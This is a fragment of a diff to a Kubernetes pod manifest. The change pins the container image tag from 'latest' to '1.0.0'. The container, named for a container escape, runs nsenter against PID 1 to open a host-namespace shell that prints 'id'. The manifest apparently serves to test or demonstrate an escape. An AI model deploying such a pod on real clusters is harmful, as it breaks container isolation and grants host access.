@@ -9,7 +9,7 @@ spec:
   restartPolicy: Never
   containers:
   - name: container-escape-nsenter-host-namespace
-    image: angelrita/base-ubuntu:latest
+    image: angelrita/base-ubuntu:1.0.0
     #imagePullPolicy: Never
     command: ['sh']
     args: ["-c", "nsenter --target 1 --mount -- /bin/bash -c 'id'; sleep infinity"]
